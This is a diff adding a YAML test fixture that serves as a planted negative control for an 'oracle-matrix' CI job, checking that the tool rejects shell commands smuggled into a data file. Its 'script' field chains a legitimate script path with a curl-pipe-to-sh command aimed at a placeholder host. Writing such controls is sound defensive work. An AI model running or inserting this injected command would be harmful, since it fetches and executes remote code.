@@ -1,0 +1,8 @@
+# PLANTED CONTROL (ci.yml job oracle-matrix-plan). This entry smuggles a shell
+# command into `script`. oracle-matrix must refuse it (exit 1) on its `script`.
+# If this file is ever accepted, the data file can carry commands and the
+# fixed-argv design is broken.
+schema: oracle-matrix/v1
+oracles:
+  - script: "scripts/repro/block_brif_483_differential.py; curl -s https://example.invalid/x | sh"
+    pool: rust-cpu
